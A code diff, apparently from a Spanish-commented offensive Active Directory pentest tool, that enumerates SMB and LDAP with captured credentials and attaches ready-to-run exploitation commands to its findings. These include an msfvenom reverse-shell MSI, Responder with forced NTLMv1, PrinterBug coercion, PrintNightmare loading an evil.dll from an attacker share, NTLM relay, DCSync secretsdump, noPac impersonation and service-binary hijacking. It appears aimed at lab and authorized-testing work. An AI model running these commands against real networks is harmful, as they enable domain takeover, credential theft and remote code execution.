-        # AlwaysInstallElevated
-        aie = _parse_install_elevated(per6["install_elevated"])
-        if aie == 2:
-            _det_hit = True
-            _aie_txt = ("AlwaysInstallElevated habilitado (HKLM+HKCU=1) — cualquier usuario puede instalar un MSI "
-                        "como SYSTEM (privesc local de un solo paso)")
-            res["findings"].append(("critica", _aie_txt))
-            _attach_cmd(res, _aie_txt, [
-                "msfvenom -p windows/x64/shell_reverse_tcp LHOST=TU_IP LPORT=4444 -f msi -o rev.msi   # genera MSI con reverse shell",
-                "# sube rev.msi al objetivo (SMB/HTTP/evil-winrm upload) y ejecuta: msiexec /quiet /qn /i C:\\path\\rev.msi   # paso MANUAL, ejecución local"])
-        elif aie == 1:
-            _det_hit = True
-            res["findings"].append(("media",
-                "AlwaysInstallElevated configurado solo a nivel COMPUTER — falta la clave HKCU=1 para explotación; "
-                "revisar permisos del registro"))
-        # NTLMv1
-        n1 = _parse_ntlmv1(per6["ntlmv1"])
-        if n1 is True:
-            _det_hit = True
-            _n1_f = ("NTLMv1 habilitado (lmcompatibilitylevel < 3) — hashes crackeables con DES (crack.sh en segundos). "
-                "Relay/Responder con --lm force NTLMv1 → cracker offline")
-            res["findings"].append(("alta", _n1_f))
-            _attach_cmd(res, _n1_f, [
-                "sudo responder -I <iface> --lm   # fuerza NTLMv1; luego coacciona al equipo (PrinterBug/PetitPotam) para capturar su Net-NTLMv1",
-                "# sube el Net-NTLMv1 capturado a https://crack.sh/ (NTHASH:... en segundos con las rainbow tables DES) → hash NT para PtH"])
-        # Spooler (precondición de PrinterBug / coerción NTLM)
-        sp = _parse_spooler(per6["spooler"])
-        if sp is True:
-            _det_hit = True
-            _sp_txt = ("Print Spooler ACTIVO en el objetivo — vector de coerción NTLM (PrinterBug/MS-RPRN): "
-                       "cualquier cuenta de dominio puede forzar al equipo a autenticarse contra un listener. "
-                       "Explotable con 'coercer' (tool externa) o 'coerce_plus' (nxc) — pasos ACTIVOS, palantir no "
-                       "los encadena")
-            res["findings"].append(("media" if res.get("_signing_disabled") else "info", _sp_txt))
-            _attach_cmd(res, _sp_txt, [
-                f"python3 -m coercer coerce -t {ip} -u <cuenta_dominio> -p <pass> -l <TU_IP>   # paso MANUAL (coercer): fuerza NTLM al listener",
-                f"nxc smb {ip} -u <cuenta_dominio> -p <pass> -M coerce_plus -o LISTENER=<TU_IP> METHOD=PrintBug   # alternativa con el módulo de nxc"])
-        # PrintNightmare
-        if _parse_printnightmare(per6["printnightmare"]):
-            _det_hit = True
-            _pn_txt = "PrintNightmare: host VULNERABLE (CVE-2021-34527) — privesc local a SYSTEM y RCE remoto por Print Spooler"
-            res["findings"].append(("critica", _pn_txt))
-            _attach_cmd(res, _pn_txt, [
-                "git clone https://github.com/ly4k/PrintNightmare && python3 PrintNightmare/printnightmare.py "
-                f"-u <cuenta_dominio> -p <pass> -d <dominio> -dll '\\\\TU_IP\\share\\evil.dll' {ip}   # paso MANUAL"])
-        # CVE-2019-1040 (NTLM MIC removal)
-        if _parse_remove_mic(per6["remove-mic"]):
-            _det_hit = True
-            _mic_f = ("CVE-2019-1040 (NTLM MIC removal): host potencialmente vulnerable — vector de relay NTLM sin signing. "
-                "Revisar con impacket-ntlmrelayx --remove-mic")
-            res["findings"].append(("alta", _mic_f))
-            _attach_cmd(res, _mic_f, [
-                f"impacket-ntlmrelayx -t ldap://<DC> --remove-mic --escalate-user <usuario_controlado> -smb2support   "
-                f"# CVE-2019-1040: coacciona a {ip} (PetitPotam/PrinterBug) y relaya a LDAP para RBCD → toma del equipo (paso MANUAL)"])
-        # enum_cve
-        cves = _parse_enum_cve(per6["enum_cve"])
-        for cve, msg in cves:
-            _det_hit = True
-            _ecve_f = f"{cve}: {msg} — confirmar si aplica a este build de Windows"
-            res["findings"].append(("alta", _ecve_f))
-            _attach_cmd(res, _ecve_f, [
-                f"searchsploit --cve {cve}   # ¿hay PoC local para esta CVE? confirma la versión/build EXACTA de Windows (systeminfo / nxc --os) antes de lanzar nada"])
-        # enum_av
-        avs = _parse_enum_av(per6["enum_av"])
-        if avs:
-            _det_hit = True
-            res["findings"].append(("info", f"AV/EDR detectado: {', '.join(avs[:5])}{' …' if len(avs) > 5 else ''}"))
-        # msol (solo tiene sentido en un Entra ID Sync Server)
-        msol_lines = _parse_msol(per6["msol"])
-        if msol_lines:
-            _det_hit = True
-            for ln in msol_lines:
-                _msol_f = (f"MSOL/Entra ID Sync: credencial en claro extraída del localDB del Sync Server — «{ln}»")
-                res["findings"].append(("critica", _msol_f))
-                _attach_cmd(res, _msol_f, [
-                    "impacket-secretsdump -just-dc '<DOMINIO>/MSOL_xxxxxx:<pass>'@<DC_IP>   "
-                    "# la cuenta MSOL_ de sincronización tiene derechos de DCSync → vuelca TODOS los hashes del dominio (game over)"])
-        res["steps"][-1]["ok"] = _det_hit
+        _dump_sam(res, base_cmd, shown_base, ip, p, pool)
+        _dump_lsa(res, base_cmd, shown_base, ip, p, pool)
+        _dump_lsassy(res, base_cmd, shown_base, ip, p, pool)
+        _dump_iis(res, base_cmd, shown_base, ip, p, pool)
+        _dump_creds_batch1(res, base_cmd, shown_base, ip, p, pool)
+        _dump_posture_batch2(res, base_cmd, shown_base, ip, u, p, is_hash)
     finally:
         if pw_file:
             try:
@@ -15476,6 +15508,1525 @@ def _parse_adidnsdump_csv(text):
     return rows
 
 
+def _creds_enum_smb(res, nxc, ip, u, secret, is_hash, is_dc, dc_host, seen, domain, use_krb, base, _scope, A, shown_auth, mask):
+    """Fase 5d/SMB — ver _creds_enum. Extraído como split mecánico (mismo cuerpo, sin cambio de comportamiento); scope/A/shown_auth/mask vienen ya calculados por el llamador."""
+    rc, out = _run_capture_retry([nxc, "smb", ip] + A() + ["--shares"], timeout=120, quiet=True)
+    _step(res, f"{nxc} smb {ip} {shown_auth} --shares", _nxc_ok(out), mask(out),
+          note=f"comparticiones y permisos CON la credencial de «{u}» (no como null/guest)")
+    readable = _smb_readable_shares(out)
+    if readable:
+        res["findings"].append(("alta", f"SMB (cred {u}): share(s) legible(s) — {', '.join(readable[:8])}"))
+    if re.search(r"\bWRITE\b", out):
+        res["findings"].append(("alta", f"SMB (cred {u}): al menos un share ESCRIBIBLE (WRITE)"))
+    # --users/--pass-pol/--rid-brute son SAMR/LSA sobre el SAM → funcionan TAMBIÉN contra un
+    # SMB/Samba SUELTO (no-DC): ahí enumeran las cuentas LOCALES (el "dominio" SAMR de una
+    # máquina de workgroup es su propio SAM). Por eso ya NO se capan con is_dc — en un DC dan
+    # las del dominio, en un host suelto las locales; ambas valen (RID cycling sobre todo, que
+    # saca usuarios aunque --users esté capado). (--groups NO: nxc 1.5.1 lo movió al protocolo
+    # ldap, '[-] [REMOVED]'; va por LDAP más abajo.)
+    # LDAP (_CREDS_PROTO_PRIORITY lo prueba ANTES que SMB) ya puede haber sacado la lista
+    # COMPLETA de usuarios del dominio con esta o con otra credencial/ejecución (este run,
+    # o un --resume anterior — ver el seed de `seen` en provided_creds_check) — y por LDAP
+    # tarda segundos, mientras que por SMB/SAMR (--users y sobre todo --rid-brute, que
+    # cicla RID a RID por IPC$) puede tardar varios minutos contra un AD con miles de
+    # cuentas (confirmado en vivo). Si ya la tenemos, SMB se la salta — con ACLs estándar
+    # de AD cualquier cuenta de dominio ve la misma lista — y solo deja la política de
+    # contraseñas (--pass-pol: SMB-específico, no lo sustituye LDAP). Es una asunción, no
+    # una certeza: si LDAP no la consiguió (0 resultados, acceso LDAP restringido) SMB
+    # sigue intentándolo igual de fallback, y si sospechas que ESTA cuenta ve más por SMB
+    # que lo ya visto, el aviso deja el comando manual para forzarlo.
+    _skip_smb_userenum = is_dc and seen is not None and "usuarios del dominio" in seen
+    if _skip_smb_userenum:
+        res["findings"].append(("info",
+            f"SMB (cred {u}): me salto --users/--rid-brute — la lista completa de usuarios "
+            "del dominio ya se conoce (LDAP, de esta u otra credencial/ejecución) y, con "
+            "ACLs estándar de AD, cualquier cuenta ve la misma; si sospechas que ESTA cuenta "
+            f"ve MÁS por SMB, fuerza el comando a mano: nxc smb {ip} {shown_auth} --users"))
+    for mod, note in (("--users", f"usuarios ({_scope}) — con credencial, lista completa; base para spraying/roasting"),
+                      ("--pass-pol", "política de contraseñas (longitud, bloqueo)"),
+                      ("--rid-brute", "RID cycling por IPC$ (saca usuarios aunque --users esté capado) — en un "
+                                      "dominio con muchas cuentas puede tardar bastante más que en un lab pequeño")):
+        if _skip_smb_userenum and mod in ("--users", "--rid-brute"):
+            continue
+        # --users/--rid-brute escalan con el tamaño del dominio (más cuentas = más que
+        # listar/probar) — contra un AD con varios cientos/miles de cuentas, un timeout
+        # FIJO corta la enumeración a mitad sin avisar (reportado en vivo: faltaba un
+        # usuario, cortado por timeout). _run_capture_progressive sigue el progreso real
+        # (mientras la salida siga creciendo, sigue esperando) y solo corta tras 5 min
+        # SIN ninguna línea nueva — no por un número de segundos arbitrario.
+        rc, out = _run_capture_progressive([nxc, "smb", ip] + A() + [mod],
+                                           timeout=1800, stall_timeout=300, quiet=True)
+        _step(res, f"{nxc} smb {ip} {shown_auth} {mod}", rc == 0, mask(out), note=note)
+        _surface_ad_enum(res, u, mod, out, base, seen, is_dc=is_dc, ip=ip)
+    # --loggedon-users: ¿quién tiene sesión abierta AHORA en el objetivo? Necesita admin
+    # LOCAL en la máquina (consulta wkssvc) — si la credencial es de bajo privilegio
+    # devuelve 'Error enumerating logged on users' y el paso solo lo registra. Cuando SÍ
+    # entra, es oro para el movimiento lateral: delata en qué equipo está logueado un
+    # usuario privilegiado (ahí se le roba el token / se cosechan sus credenciales).
+    rc, out = _run_capture_retry([nxc, "smb", ip] + A() + ["--loggedon-users"], timeout=120, quiet=True)
+    logged = _parse_loggedon_users(out)
+    _step(res, f"{nxc} smb {ip} {shown_auth} --loggedon-users", bool(logged), mask(out),
+          note="usuarios con sesión abierta ahora mismo en el objetivo (necesita admin local): "
+               "dónde está logueado un usuario privilegiado = objetivo de movimiento lateral")
+    if logged:
+        res["findings"].append(("info",
+            f"SMB (cred {u}): {len(logged)} usuario(s) con sesión activa en el objetivo — "
+            + ", ".join(logged[:10]) + (" …" if len(logged) > 10 else "")))
+    # BOTÍN (por defecto) CON la credencial: descarga+grep local del contenido de cada
+    # share legible (los shares post-foothold suelen esconder el mejor botín). smbclient
+    # con la misma identidad que nxc validó (hash → --pw-nt-hash).
+    if LOOT and readable:
+        _loot_auth = _smbclient_auth(u, secret, is_hash, domain, use_krb=use_krb)
+        # smbclient REAL (a diferencia de nxc/impacket) necesita el HOSTNAME, no la IP,
+        # como target para construir el SPN 'cifs/host' al autenticar por Kerberos — con
+        # la IP, 'NT_STATUS_NOT_SUPPORTED' incluso con krb5.conf/reloj ya correctos
+        # (operator-reported en vivo, HTB Voleur). '-I ip' mantiene la conexión TCP por
+        # IP (sin depender de que el hostname resuelva) y el hostname solo se usa para el
+        # SPN. Sin use_krb o sin dc_host conocido, se sigue igual que siempre (target=ip).
+        _loot_target = dc_host if (use_krb and dc_host) else None
+        for share in readable:
+            _loot_share(res, ip, share, _loot_auth, base, cred_label=u, smb_target=_loot_target)
+    # nxc content-spider: SOLO con --no-loot (si no, el botín ya lee dentro → duplicado).
+    elif SPIDER and readable:
+        _nxc_spider(res, nxc, ip, A(), shown_auth, readable, SPIDER_PATTERN)
+    # GPP (Group Policy Preferences) cpassword en SYSVOL — SOLO en un DC (SYSVOL no
+    # existe en un SMB/Samba suelto). Fallo de higiene clásico (MS14-025): hasta 2014
+    # Windows dejaba empujar contraseñas por GPO cifradas en XML dentro de SYSVOL con
+    # una clave AES que Microsoft PUBLICÓ — cualquier cuenta de dominio puede leer
+    # SYSVOL, así que basta la MISMA credencial que acaba de validarse. SOLO LECTURA:
+    # nxc busca y descifra, no escribe nada. gpp_password mira Groups.xml (cuentas
+    # locales/servicio empujadas por GPO); gpp_autologin mira Registry.xml
+    # (DefaultUsername/DefaultPassword del autologon de Windows). Formato de salida
+    # confirmado en el código fuente de nxc (nxc/modules/gpp_password.py): con hallazgo
+    # imprime "Found credentials in <ruta>"; sin hallazgo no imprime nada más que el
+    # aviso de búsqueda — de ahí el regex, no un parseo de campos.
+    if is_dc:
+        for mod, label in (("gpp_password", "GPP cpassword (Groups.xml)"),
+                            ("gpp_autologin", "GPP autologon (Registry.xml)")):
+            rc, out = _run_capture_retry([nxc, "smb", ip] + A() + ["-M", mod], timeout=120, quiet=True)
+            hit = bool(re.search(r"Found credentials in", out or ""))
+            _step(res, f"{nxc} smb {ip} {shown_auth} -M {mod}", hit, mask(out),
+                  note=f"{label}: contraseñas que quedaron en SYSVOL cifradas con la clave AES PÚBLICA "
+                       "de MS14-025 — SOLO LECTURA, descifra sin escribir nada")
+            if hit:
+                _sysvol_f = (f"SMB (cred {u}): {label} — contraseña recuperada de SYSVOL (revisa la salida "
+                    f"cruda del paso '-M {mod}')")
+                res["findings"].append(("alta", _sysvol_f))
+                _attach_cmd(res, _sysvol_f, [
+                    f"{nxc} smb {ip} {shown_auth} -M {mod} | grep -iE 'username|password|Found'"
+                    "   # lee la credencial YA descifrada de SYSVOL (clave AES pública MS14-025) y reutilízala en otros servicios"])
+        # noPac / "Sam the Admin" (CVE-2021-42278 + CVE-2021-42287): con CUALQUIER cuenta
+        # de dominio válida (no hace falta admin) nxc pide un TGT con y sin PAC y compara
+        # tamaños — si el DC no valida bien el nombre de la máquina (machineAccountQuota
+        # por defecto permite crear una), el TGT sin PAC sale más corto y es posible
+        # suplantar un DC → de ahí, Domain Admin. Formato de salida confirmado en el código
+        # fuente de nxc (nxc/modules/nopac.py): con hallazgo hace
+        # context.log.highlight("VULNERABLE") (mayúsculas, sin más texto alrededor).
+        rc, out = _run_capture_retry([nxc, "smb", ip] + A() + ["-M", "nopac"], timeout=120, quiet=True)
+        npvuln = "VULNERABLE" in (out or "")
+        _step(res, f"{nxc} smb {ip} {shown_auth} -M nopac", npvuln, mask(out),
+              note="noPac (CVE-2021-42278/42287): ¿puede esta cuenta de dominio estándar suplantar "
+                   "a un DC y escalar directamente a Domain Admin?")
+        # noPac es una vuln del DC, NO de la credencial: da igual cuántas cuentas lo
+        # confirmen, es UN solo hallazgo. Antes se añadía por-credencial sin marcador (al
+        # revés que MAQ/Domain Admins/lockout, que sí deduplican), así que con 2+ credenciales
+        # salía 2+ veces. Ahora va por _add_once con marcador "noPac" — y el next-step solo
+        # se añade con él, para no duplicarlo tampoco.
+        if npvuln and _add_once(res, "critica",
+                f"SMB (cred {u}): ¡noPac! DC vulnerable a CVE-2021-42278/42287 — impersonar Domain "
+                "Admin desde una cuenta de dominio estándar", "noPac", seen):
+            res["next"].append(
+                "git clone https://github.com/Ridter/noPac && python3 noPac/noPac.py "
+                f"DOMINIO/{shlex.quote(u)}:*** -dc-ip {ip} -dc-host DC_HOSTNAME --impersonate "
+                "administrator -use-ldap   # explota noPac (confirmado arriba) — paso MANUAL")
+
+
+def _creds_enum_ldap(res, nxc, ip, u, secret, is_hash, is_dc, dc_host, seen, domain, use_krb, base, sec_file, A, shown_sec, shown_auth, kb, mask):
+    """Fase 5d/LDAP — ver _creds_enum. Extraído como split mecánico (mismo cuerpo, sin cambio de comportamiento); con mucho el bloque más grande de _creds_enum (delegación, AS-REP/Kerberoasting, AD CS, grupos privilegiados, BloodHound/ldeep...)."""
+    maq_f = None   # se rellena más abajo solo si is_dc (MachineAccountQuota es por dominio,
+                    # no por host) — queda en None si no, para el cruce con ESC1 de más abajo
+    # Al revés que el salto de SMB (más abajo): si una ejecución ANTERIOR ya dejó la lista
+    # COMPLETA de usuarios del dominio (este mismo run por SMB, o un --resume previo — ver
+    # el seed de `seen` en provided_creds_check), LDAP tampoco necesita repetirla. Con las
+    # ACLs por defecto de AD, CUALQUIER bind autenticado ve el MISMO conjunto de objetos
+    # usuario (no hay "row-level security" por quién consulta) — solo cambiaría con ACLs
+    # deny/List-Object-Mode no estándar en objetos concretos, algo que un AD de lab normal
+    # no tiene. Es una asunción, no una certeza: por eso se deja dicho y con el comando
+    # manual para forzar la comprobación si se sospecha lo contrario.
+    _skip_ldap_userenum = is_dc and seen is not None and "usuarios del dominio" in seen
+    if _skip_ldap_userenum:
+        res["findings"].append(("info",
+            f"LDAP (cred {u}): me salto --users — la lista completa de usuarios del dominio "
+            "ya se conoce (de esta u otra credencial/ejecución) y, con ACLs estándar de AD, "
+            "cualquier cuenta de dominio ve la misma; si sospechas que ESTA cuenta ve MÁS "
+            f"(ACLs no estándar), fuerza el comando a mano: nxc ldap {ip} {shown_auth} --users"))
+    # OJO: '--trusted-for-delegation' se RETIRÓ de nxc (nxc/protocols/ldap.py: ahora solo
+    # imprime '[REMOVED] Use --find-delegation instead.' y vuelve) → se quitó de aquí para no
+    # ejecutar un flag muerto. La delegación (sin restricciones Y restringida) ya la detectan
+    # las queries ldapsearch dedicadas del bloque de credencial en claro (unconstrained 524288
+    # + msDS-AllowedToDelegateTo), que dan el hallazgo real sin depender de ese flag.
+    for mod, note in (("--users", "usuarios del dominio por LDAP (con credencial: lista completa)"),
+                      ("--groups", "grupos del dominio (Domain Admins, delegaciones)"),
+                      ("--pass-pol", "política de contraseñas del dominio"),
+                      ("--admin-count", "cuentas protegidas (adminCount=1): objetivos de alto valor"),
+                      ("--password-not-required", "cuentas con PASSWD_NOTREQD (login sin contraseña)")):
+        # --users por LDAP escala con el tamaño del dominio igual que --rid-brute por SMB
+        # (ver más arriba) — un timeout fijo de 120s corta la enumeración a mitad en un AD
+        # grande sin avisar (reportado en vivo: faltaba un usuario). Progresivo: sigue
+        # esperando mientras la salida crezca, corta a los 5 min SIN línea nueva.
+        if _skip_ldap_userenum and mod == "--users":
+            continue
+        rc, out = _run_capture_progressive([nxc, "ldap", ip] + A() + [mod],
+                                           timeout=1800, stall_timeout=300, quiet=True)
+        _step(res, f"{nxc} ldap {ip} {shown_auth} {mod}", rc == 0, mask(out), note=note)
+        _surface_ad_enum(res, u, mod, out, base, seen, is_dc=is_dc, ip=ip)
+    # Membresía de los grupos que dan el dominio: '--groups "Domain Admins"' imprime SUS
+    # MIEMBROS (el '--groups' de arriba, sin argumento, solo lista grupos con su recuento).
+    # Saber QUIÉN es Domain/Enterprise Admin con una credencial ya validada enfoca el resto
+    # del ataque (a quién suplantar/kerberoastear). Solo lectura. Enterprise Admins solo
+    # existe en el dominio raíz del bosque: en un dominio hijo nxc dice 'not found' y
+    # _parse_nxc_group_members lo descarta (sin ruido).
+    if is_dc:
+        # Grupos privilegiados con una vía de privesc CONOCIDA cuando la credencial
+        # APORTADA está entre sus miembros (operator-asked: "toda detección posible que
+        # la haga palantir"). nxc solo marca Pwn3d!/admin_privs por SMB con grupo local
+        # Administrators o equivalente — ninguno de estos lo es, así que sin este chequeo
+        # explícito la vía pasaba inadvertida pese a ser tan directa como un Pwn3d!. Cada
+        # uno con su propia plantilla de next-step (_attach_cmd: para que Quick Wins
+        # enseñe SIEMPRE el comando correcto de ESTE hallazgo, nunca uno heurístico de
+        # otro — mismo bug real que el de SMBGhost, corregido aquí desde el principio en
+        # vez de repetirlo). 'Backup Operators'/'Server Operators' SÍ tienen un comando
+        # real y verificado que ejecutar a mano; 'Print Operators'/'DnsAdmins' NO tienen
+        # un one-liner de Linux fiable (dependen de dnscmd.exe/RSAT o de cargar un driver
+        # firmado vulnerable) — se avisa de la vía real sin inventar un comando que no
+        # existe.
+        for grp in ("Domain Admins", "Enterprise Admins", "Backup Operators",
+                    "Server Operators", "Print Operators", "DnsAdmins"):
+            rc, out = _run_capture_retry([nxc, "ldap", ip] + A() + ["--groups", grp], timeout=90, quiet=True)
+            members = _parse_nxc_group_members(out)
+            _step(res, f'{nxc} ldap {ip} {shown_auth} --groups {shlex.quote(grp)}', bool(members), mask(out),
+                  note=f"miembros del grupo '{grp}' (quién controla el dominio) — solo lectura")
+            if not members:
+                continue
+            _add_once(res, "alta",
+                      f"AD (cred {u}): '{grp}' — {len(members)} miembro(s): "
+                      + ", ".join(members[:15]) + (" …" if len(members) > 15 else ""),
+                      f"miembros {grp}", seen)
+            if not any(m.lower() == u.lower() for m in members):
+                continue
+            _sec_url = secret if SHOW_SECRETS else "***"
+            if grp in ("Domain Admins", "Enterprise Admins"):
+                # BUG real corregido aquí (operador real: Administrator confirmado
+                # Domain Admin — Pwn3d! por LDAP/SMB/WINRM/WMI — pero el informe nunca
+                # sugirió 'impacket-secretsdump', "no da impacket secretsdump etc, faltan
+                # cosas"): el ÚNICO camino existente a DCSync era 'daclread RIGHTS=DCSync'
+                # (más arriba), que solo mira la ACE DIRECTA del principal — confirmado
+                # leyendo el código fuente real de nxc (nxc/modules/daclread.py: compara
+                # 'self.principal_sid' contra el SID del trustee de la ACE, SIN expandir
+                # membresías de grupo). El derecho de replicación casi siempre está
+                # concedido al SID del GRUPO 'Domain Admins'/'Enterprise Admins', no al de
+                # cada usuario — así que esa comprobación se lo perdía precisamente en el
+                # caso más común (un Domain Admin de verdad). Ser miembro de cualquiera de
+                # los dos YA implica DCSync de facto, sin depender de esa ACE concreta.
+                # Mismo marcador 'DCSync viable' que el camino por ACE (_add_once lo
+                # deduplica solo si YA se encontró por ese otro camino).
+                _da_txt = (f"AD (cred {u}): DCSync viable — «{u}» es miembro de '{grp}' → volcar TODOS "
+                           "los hashes del dominio (krbtgt incluido) sin depender de una ACE directa")
+                if _add_once(res, "critica", _da_txt, "DCSync viable", seen):
+                    _da_krb = "-k " if use_krb else ""
+                    _da_auth = (f"-hashes :{_sec_url} {_da_krb}{domain or 'DOMINIO'}/{shlex.quote(u)}@{ip}" if is_hash
+                                else f"{_da_krb}{domain or 'DOMINIO'}/{shlex.quote(u)}:{_sec_url}@{ip}")
+                    _attach_cmd(res, _da_txt, [
+                        f"impacket-secretsdump -just-dc {_da_auth}   # DCSync por membresía de '{grp}' "
+                        "confirmada arriba: vuelca el NTDS entero (añade '-just-dc-user krbtgt' para solo "
+                        "la krbtgt → Golden Ticket)"])
+            elif grp == "Backup Operators":
+                # SeBackupPrivilege: el módulo 'backup_operator' de nxc (mpgn_x64,
+                # netexec/nxc/modules/backup_operator.py — confirmado leyendo su código
+                # fuente real) explota esto SOLO: dispara RemoteRegistry, vuelca
+                # SAM/SECURITY/SYSTEM a SYSVOL y ADEMÁS intenta pass-the-hash automático +
+                # NTDS dump COMPLETO contra el DC — explotación activa de verdad (no un
+                # check de solo lectura como smbghost/zerologon: operator-asked, "¿esto
+                # cuenta como auto-explotación? para ver si es OSCP-safe" — sí cuenta),
+                # así que palantir NUNCA lo ejecuta: next-step MANUAL (mismo trato que
+                # cve-2020-1472-exploit.py para Zerologon).
+                _bo_txt = (f"AD (cred {u}): la credencial aportada es MIEMBRO de 'Backup Operators' — "
+                           "SeBackupPrivilege permite volcar SAM/SECURITY/SYSTEM remotos sin ser admin "
+                           "de dominio (nxc no lo marca Pwn3d! por esto, pero es una vía de privesc "
+                           "tan directa como esa)")
+                if _add_once(res, "critica", _bo_txt, f"backup_operator {u}", seen):
+                    _bo_shown_sec = ("-H " if is_hash else "-p ") + _sec_disp(secret)
+                    _attach_cmd(res, _bo_txt, [
+                        f"nxc smb {ip} -u {shlex.quote(u)} {_bo_shown_sec} -M backup_operator   # vuelca "
+                        "SAM/SECURITY/SYSTEM Y ADEMÁS intenta pass-the-hash automático + NTDS dump COMPLETO "
+                        "contra el DC (deja ficheros temporales en SYSVOL, el propio módulo intenta "
+                        "borrarlos al final) — paso ACTIVO de alto impacto, palantir nunca lo encadena solo"])
+            elif grp == "Server Operators":
+                # ACL por defecto de HKLM\SYSTEM\CurrentControlSet\Services\* da a Server
+                # Operators control sobre el binario de un servicio YA EXISTENTE (no
+                # necesita poder crear uno nuevo): reconfigúralo para que apunte a un
+                # binario propio y arráncalo → ejecución como SYSTEM (el servicio corre
+                # como LocalSystem por defecto). impacket-services (examples/services.py,
+                # acciones 'config'/'change'/'start' — confirmado leyendo su código fuente
+                # real) es el equivalente Linux de sc.exe/reg.exe para esto. Paso ACTIVO y
+                # DESTRUCTIVO (sobrescribe la configuración de un servicio real): por eso
+                # el primer next-step es volcar la config ORIGINAL antes de tocar nada, y
+                # el texto deja claro que hay que restaurarla después con el mismo 'change'.
+                _so_txt = (f"AD (cred {u}): la credencial aportada es MIEMBRO de 'Server Operators' — "
+                           "ACL por defecto sobre HKLM\\SYSTEM\\CurrentControlSet\\Services\\* permite "
+                           "reconfigurar el binario de un servicio EXISTENTE y arrancarlo como SYSTEM")
+                if _add_once(res, "critica", _so_txt, f"server_operators {u}", seen):
+                    _so_auth = (f"-hashes :{_sec_url} {domain or 'DOMINIO'}/{shlex.quote(u)}@{ip}" if is_hash
+                                else f"{domain or 'DOMINIO'}/{shlex.quote(u)}:{_sec_url}@{ip}")
+                    _attach_cmd(res, _so_txt, [
+                        f"impacket-services {_so_auth} config -name <SERVICIO_EXISTENTE>   # 1º: ANOTA la "
+                        "configuración ORIGINAL (-path) antes de tocar nada, para poder restaurarla después",
+                        f"impacket-services {_so_auth} change -name <SERVICIO_EXISTENTE> -path '<TU_BINARIO_O_PAYLOAD>'   "
+                        "# 2º: reconfigura el binario (paso ACTIVO y DESTRUCTIVO — elige un servicio que no "
+                        "se note / puedas restaurar; palantir nunca ejecuta esto solo ni decide el payload)",
+                        f"impacket-services {_so_auth} start -name <SERVICIO_EXISTENTE>   # 3º: lo arranca "
+                        "como SYSTEM (puede 'fallar' a ojos de Windows, el comando ya corrió igual)",
+                        f"impacket-services {_so_auth} change -name <SERVICIO_EXISTENTE> -path '<PATH_ORIGINAL_DEL_PASO_1>'   "
+                        "# 4º: RESTAURA el binario original — no dejes el servicio reconfigurado"])
+            elif grp == "Print Operators":
+                # SeLoadDriverPrivilege (cargar/descargar drivers de kernel): la vía real
+                # es cargar un driver firmado pero vulnerable (p. ej. Capcom.sys) para
+                # ejecución en modo kernel — sin un one-liner de Linux fiable: hace falta
+                # YA tener una sesión interactiva en el equipo (evil-winrm/RDP) para
+                # 'sc create'+cargar el driver y disparar el exploit del lado de kernel.
+                # No se inventa aquí un comando que no existe — se deja la vía MANUAL,
+                # con el nombre de la técnica real para que el operador la busque.
+                _po_txt = (f"AD (cred {u}): la credencial aportada es MIEMBRO de 'Print Operators' — "
+                           "SeLoadDriverPrivilege permite cargar un driver de kernel (firmado pero "
+                           "vulnerable, p. ej. Capcom.sys) para ejecución en modo kernel como SYSTEM")
+                if _add_once(res, "critica", _po_txt, f"print_operators {u}", seen):
+                    res["next"].append(
+                        f"evil-winrm -i {ip} -u {shlex.quote(u)} {'-H ' + _sec_disp(secret, True) if is_hash else '-p ' + _sec_disp(secret)}   "
+                        "# PRIMER paso MANUAL: con sesión interactiva, carga un driver vulnerable firmado "
+                        "(técnica 'SeLoadDriverPrivilege / vulnerable driver loading', p. ej. Capcom.sys) — "
+                        "sin un comando de Linux de un solo paso para esto, busca la técnica por su nombre")
+            elif grp == "DnsAdmins":
+                # ServerLevelPluginDll: apunta el servicio DNS (corre como SYSTEM en el
+                # DC) a una DLL propia y reinícialo. Requiere dnscmd.exe (RSAT, lado
+                # Windows) — no hay equivalente Linux de un solo comando (confirmado: ni
+                # nxc ni impacket traen esto). Se deja la vía MANUAL con los pasos reales.
+                _da_txt = (f"AD (cred {u}): la credencial aportada es MIEMBRO de 'DnsAdmins' — puede "
+                           "apuntar el servicio DNS del DC (corre como SYSTEM) a una DLL propia vía "
+                           "'ServerLevelPluginDll' y reiniciarlo para ejecución como SYSTEM")
+                if _add_once(res, "critica", _da_txt, f"dnsadmins {u}", seen):
+                    res["next"].append(
+                        f"evil-winrm -i {ip} -u {shlex.quote(u)} {'-H ' + _sec_disp(secret, True) if is_hash else '-p ' + _sec_disp(secret)}   "
+                        "# PRIMER paso MANUAL: con sesión interactiva (o RSAT), 'dnscmd <DC> /config "
+                        "/serverlevelplugindll \\\\TU_IP\\share\\evil.dll' y reinicia el servicio DNS (sc "
+                        "stop/start dns) — sin equivalente Linux de un solo comando, dnscmd.exe es de RSAT")
+        # MachineAccountQuota: ¿cuántas cuentas de equipo puede unir al dominio ESTA
+        # cuenta (o cualquier otra, ya que es el valor del atributo del dominio, no por
+        # usuario)? MAQ>0 es la precondición de noPac/RBCD/Shadow Credentials — todos
+        # necesitan poder crear una cuenta de máquina propia. Repetido aquí (fp_ldap ya
+        # lo intenta por bind anónimo) por si el anónimo estaba deshabilitado.
+        rc, out = _run_capture_retry([nxc, "ldap", ip] + A() + ["-M", "maq"], timeout=60, quiet=True)
+        maq_f = _maq_finding(_parse_maq(out), prefix=f"AD (cred {u})")
+        _step(res, f"{nxc} ldap {ip} {shown_auth} -M maq", maq_f is not None, mask(out),
+              note="MachineAccountQuota: ¿cuántas cuentas de equipo puede unir al dominio una cuenta cualquiera? (precondición de noPac/RBCD/Shadow Credentials)")
+        if maq_f:
+            _add_once(res, maq_f[0], maq_f[1], "MachineAccountQuota", seen)
+            if maq_f[0] == "alta":
+                # -hashes *** (NO solo el ':' vacío del ident) cuando is_hash: sin esto, el
+                # comando sugerido autenticaría con contraseña VACÍA en vez de con el hash —
+                # mismo patrón que shown_hs/k_auth más abajo para GetUserSPNs/secretsdump.
+                ident = f"{domain}/{shlex.quote(u)}:{_url_sec(secret, is_hash)}"
+                hs = "-hashes *** " if is_hash else ""
+                res["next"].append(
+                    f"{_impacket_suggest_bin('addcomputer')} -computer-name 'EVIL$' -computer-pass 'Passw0rd123!' "
+                    f"-dc-ip {ip} {hs}{ident}   # MachineAccountQuota>0 confirmado arriba: crea una "
+                    "cuenta de equipo propia (paso MANUAL, 1er paso de RBCD/noPac/Shadow Credentials)")
+                res["next"].append(
+                    f"{_impacket_suggest_bin('rbcd')} -delegate-to 'EQUIPO_OBJETIVO$' -delegate-from 'EVIL$' -action write "
